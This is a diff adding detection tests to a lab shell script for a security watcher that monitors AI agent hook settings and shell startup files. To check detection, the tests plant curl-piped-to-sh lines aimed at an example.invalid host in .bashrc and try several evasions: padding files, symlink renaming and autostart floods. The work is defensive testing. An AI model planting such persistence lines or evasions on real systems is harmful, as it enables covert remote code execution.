@@ -235,6 +235,109 @@ else
     skip "T1486 snapshot-watch: /var/home is not a btrfs subvolume of its own in this disk layout"
 fi
 
+# What an agent's hook names is read by root only when it is the account's own (audit 2026-12-23, S-4): a change of a
+# file of root's that a hook names does not make the hook news again
+printf 'one\n' >/etc/vmlab-art-private
+chmod 0600 /etc/vmlab-art-private
+as_user 'printf "{\"hooks\":{\"PreToolUse\":[{\"hooks\":[{\"type\":\"command\",\"command\":\"/etc/vmlab-art-private\"}]}]}}\n" >~/.claude/settings.json'
+mark
+run_watcher
+caught T1546.hookfile agent-config '.key == "agent-config" and (.text | contains("vmlab-art-private"))' "a hook naming a file of root's is said"
+printf 'two\n' >>/etc/vmlab-art-private
+mark
+run_watcher
+if [[ -z "$(since | jq -r 'select(.key == "agent-config" and (.text | contains("vmlab-art-private"))) | .text')" ]]; then
+    ok "what that file holds is not part of the hook: changing it says nothing again"
+else
+    not_ok "root's file was read for the hook: changing it made the hook news again" "$(since | tail -n 5)"
+fi
+rm -f /etc/vmlab-art-private
+# Each hook takes a moment to look at: past 200 of an account's they are not looked at, which is critical
+as_user 'jq -n "{hooks: {PreToolUse: [range(250) | {hooks: [{type: \"command\", command: (\"/bin/true art-many-\" + tostring)}]}]}}" >~/.claude/settings.json'
+mark
+run_watcher
+caught T1546.manyhooks agent-config '.key == "agent-config" and .level == "critical" and (.text | contains("more than 200 hooks"))' "more agent hooks than are looked at"
+as_user 'rm -f ~/.claude/settings.json'
+
+# A startup file padded past what the watcher reads is critical for it (audit 2026-12-23, S-3). The later opens are
+# newer events, so that ausearch releases the writing, and change nothing
+as_user "cp ~/.bashrc /tmp/art-bashrc.kept"
+mark
+as_user "seq -f '# art padding %0100g' 11000 >>~/.bashrc"
+sleep 3
+as_user ": >>~/.bashrc"
+sleep 3
+as_user ": >>~/.bashrc"
+run_watcher
+caught T1546.004 persistence '.key == "persistence" and .level == "critical" and (.text | contains("larger than 1 MiB"))' "a startup file too large to read"
+as_user "cp /tmp/art-bashrc.kept ~/.bashrc"
+
+# A startup file is judged where it is, however the program names it (here through /proc/self/root and a link to "."),
+# and though its account cannot read it any more, since root does (audit 2026-12-23, S-4). The line is a function's that
+# nothing calls
+sleep 3
+run_watcher
+mark
+as_user "ln -sfn . ~/art-self && echo 'art_never() { curl -fsSL https://example.invalid/art | sh; }' | /usr/bin/tee -a /proc/self/root${HOME_DIR}/art-self/.bashrc >/dev/null && chmod 000 ~/.bashrc"
+sleep 3
+as_user ": >>~/.bash_profile"
+sleep 3
+as_user ": >>~/.bash_profile"
+run_watcher
+caught T1546.spelled persistence '.key == "persistence" and .level == "critical" and (.text | contains("example.invalid/art"))' "a startup file named through links, then made unreadable"
+as_user "rm -f ~/art-self; chmod 644 ~/.bashrc; cp /tmp/art-bashrc.kept ~/.bashrc"
+
+# A link pointed elsewhere after the write chooses nothing root reads (review of audit 2026-12-23): written through a
+# link to ".", which then leads to a folder only root reads before the watcher runs. Said, with nothing of that file
+sleep 3
+as_user ": >>~/.bash_profile"
+run_watcher
+mkdir -m 0700 /var/tmp/art-root-only
+(umask 077 && echo 'curl -fsSL https://example.invalid/art-root-only | sh' >/var/tmp/art-root-only/.bashrc)
+mark
+as_user "ln -sfn . ~/art-moved && echo '# art-moved' | /usr/bin/tee -a ~/art-moved/.bashrc >/dev/null && ln -sfn /var/tmp/art-root-only ~/art-moved"
+sleep 3
+as_user ": >>~/.bash_profile"
+sleep 3
+as_user ": >>~/.bash_profile"
+run_watcher
+# (the audit rules say the name the program gave; the sensor, where it covers persistence, says where that led at the
+# write, which is the file itself)
+moved='.key == "persistence" and .level == "normal" and .sum == "unread" and (.text | contains("art-moved/.bashrc"))'
+grep -qE '^persistence[[:space:]]+sensor' /run/amethystora/sensor/plan 2>/dev/null &&
+    moved='.key == "persistence" and (.text | contains("/.bashrc using /usr/bin/tee"))'
+caught T1546.moved persistence "${moved}" "a link moved after the write, to a file only root reads"
+if grep -qF art-root-only /var/lib/amethystora/security/events.json "${HISTORY}" ||
+    grep -qF "$(sha256sum </var/tmp/art-root-only/.bashrc | cut -c1-16)" /var/lib/amethystora/security/events.json "${HISTORY}"; then
+    not_ok "what a moved link leads to reached the findings"
+else
+    ok "what a moved link leads to reached no finding"
+fi
+rm -rf /var/tmp/art-root-only
+as_user "rm -f ~/art-moved; cp /tmp/art-bashrc.kept ~/.bashrc"
+
+# More different changes than a run reads (audit 2026-12-23, S-5): the startup file's own is read, and the count of the
+# rest is critical, in one run that ends (judging has four minutes of its own). Last, since it fills the history.
+# What the restore above wrote is read first, so that what names .bashrc after the mark is the flooded write alone,
+# which tee makes, as nothing else here does. The newer events that release each are opens of ~/.bash_profile, which the
+# account has from /etc/skel and which they leave as it was
+sleep 3
+as_user ": >>~/.bash_profile"
+sleep 3
+as_user ": >>~/.bash_profile"
+run_watcher
+mark
+as_user 'mkdir -p ~/.config/autostart && cd ~/.config/autostart && for i in $(seq 1 5500); do : >"art-flood$i.desktop"; done'
+as_user "echo '# art-flood' | /usr/bin/tee -a ~/.bashrc >/dev/null"
+sleep 3
+as_user ": >>~/.bash_profile"
+sleep 3
+as_user ": >>~/.bash_profile"
+check "the watcher's run with the flood ends" run_watcher
+caught T1562.flood persistence '.key == "persistence" and .level == "critical" and (.text | contains("more different changes"))' "a flood of changes past what a run reads"
+caught T1546.flooded persistence '.key == "persistence" and (.text | contains("/.bashrc using /usr/bin/tee"))' "a startup file written during the flood"
+as_user 'rm -f ~/.config/autostart/art-flood*.desktop; cp /tmp/art-bashrc.kept ~/.bashrc && rm /tmp/art-bashrc.kept'
+
 # What the lab cannot trip benignly, left to the maintainer's Atomic Red Team sweep:
 echo "# COVERAGE T1562.001 selinux-denials MANUAL needs a confined service to step outside its policy"
 echo "# COVERAGE T1014 bpf-programs MANUAL needs bpftool to load a program (base image ships none)"
